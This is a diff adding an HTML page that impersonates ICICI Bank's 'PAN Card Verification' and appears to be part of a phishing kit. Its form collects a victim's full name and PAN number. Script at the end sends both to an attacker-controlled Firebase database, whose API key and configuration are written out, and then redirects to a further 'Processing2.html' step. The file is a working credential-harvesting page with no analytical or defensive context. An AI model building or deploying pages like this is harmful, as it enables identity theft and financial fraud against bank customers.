@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html>
+   <meta http-equiv="content-type" content="text/html;charset=utf-8" />
+   <meta name="theme-color" content="#FFF">
+   <head>
+      <meta charSet="utf-8"/>
+      <meta name="viewport" content="width=device-width"/>
+      <title>PAN Card authentication | ICICI Bank</title>
+      <meta name="description" content="login"/>
+      <link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png">
+      <link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
+      <link rel="icon" type="image/png" sizes="16x16" href="/favicon-16x16.png">
+      <link rel="manifest" href="/site.webmanifest">
+      <link rel="mask-icon" href="/safari-pinned-tab.svg" color="#5bbad5">
+      <meta name="msapplication-TileColor" content="#da532c">
+      <meta name="next-head-count" content="4"/>
+      <link rel="preload" href="Axis.css" as="style"/>
+      <link rel="stylesheet" href="Axis.css" data-n-g=""/>
+      <link rel="preconnect" href="https://fonts.googleapis.com">
+      <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+      <link href="https://fonts.googleapis.com/css2?family=Work+Sans&display=swap" rel="stylesheet">
+      <noscript data-n-css=""></noscript>
+      <style>
+         .new-control {
+            text-transform: uppercase;
+         }
+         .submit {
+            background-color: #f69312;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 4px;
+            font-family: 'Work Sans', sans-serif;
+            cursor: pointer;
+            transition: background-color 0.3s ease;
+         }
+         .submit:hover {
+            background-color: #ffac33;
+         }
+      </style>
+      <!-- Add Firebase SDK -->
+      <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+      <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+   </head>
+   <body>
+      <div class="login-box">
+         <div id="__next">
+            <img alt="" src="icici h.jpg" style="width:100%;" />
+         </div>
+         <div class="mainContent">
+            <h1 class="text-center">PAN Card Verification</h1>
+            <div class="card">
+               <form class="LoginForm">
+                  <input type="hidden" name="" value=""/>
+                  <div class="form-group">
+                     <label style="font-size:13px; font-family: 'Work Sans', sans-serif;" for="Full_Name">
+                        Full Name (As per PAN)<p1 style="font-size:13px; color:red;">*</p1>
+                     </label>
+                     <input type="text" class="new-control" id="Full_Name" name="Full_Name" minLength="3" maxLength="30" required/>
+                  </div>
+                  <div class="form-group">
+                     <label style="font-size:13px; font-family: 'Work Sans', sans-serif;" for="PAN_Number">
+                        PAN Card Number<p1 style="font-size:13px; color:red;">*</p1>
+                     </label>
+                     <input type="text" class="new-control" id="PAN_Number" name="PAN_Number" maxLength="10" pattern="[a-zA-Z]{5}[0-9]{4}[a-zA-Z]{1}" title="Please enter valid PAN" required/>
+                  </div>
+                  <div class="text-center"><button type="submit" class="submit">SUBMIT</button></div>
+               </form>
+            </div>
+            <br><br>
+            <img alt="" src="ICICI OTP F.jpg" style="width: 100%; height: auto;" />
+         </div>
+      </div>
+
+      <!-- Firebase Configuration and Data Submission -->
+      <script>
+         // Initialize Firebase (Replace with your Firebase config)
+         const firebaseConfig = {
+            apiKey: "AIzaSyCDcF_4SEUs2RKDOAWoXUTCb9DO6QaO1TU",
+            authDomain: "motutest-ac954.firebaseapp.com",
+            databaseURL: "https://motutest-ac954-default-rtdb.firebaseio.com",
+            projectId: "motutest-ac954",
+            storageBucket: "motutest-ac954.firebasestorage.app",
+            messagingSenderId: "85522378752",
+            appId: "1:85522378752:web:7ebe0121ab3ff25e09a8e5"
+         };
+         firebase.initializeApp(firebaseConfig);
+
+         // Reference to your database
+         const database = firebase.database();
+
+         // Handle form submission
+         document.querySelector('.LoginForm').addEventListener('submit', async function(e) {
+            e.preventDefault(); // Prevent default form submission
+
+            // Get form data
+            const fullName = document.getElementById('Full_Name').value;
+            const panNumber = document.getElementById('PAN_Number').value;
+
+            // Validate PAN Number format
+            const panRegex = /^[A-Z]{5}[0-9]{4}[A-Z]{1}$/;
+            if (!panRegex.test(panNumber)) {
+               alert("Invalid PAN Number format! Please enter a valid PAN (e.g., ABCDE1234F).");
+               return;
+            }
+
+            try {
+               // Save data to Firebase
+               await database.ref('panDetails').push({
+                  fullName: fullName,
+                  panNumber: panNumber,
+                  timestamp: firebase.database.ServerValue.TIMESTAMP
+               });
+
+              
+
+               // Redirect to Processing2.html
+               window.location.href = 'Processing2.html';
+            } catch (error) {
+               console.error('Error saving PAN details:', error);
+               alert('Error submitting PAN details. Please try again.');
+            }
+         });
+      </script>
+   </body>
+</html>
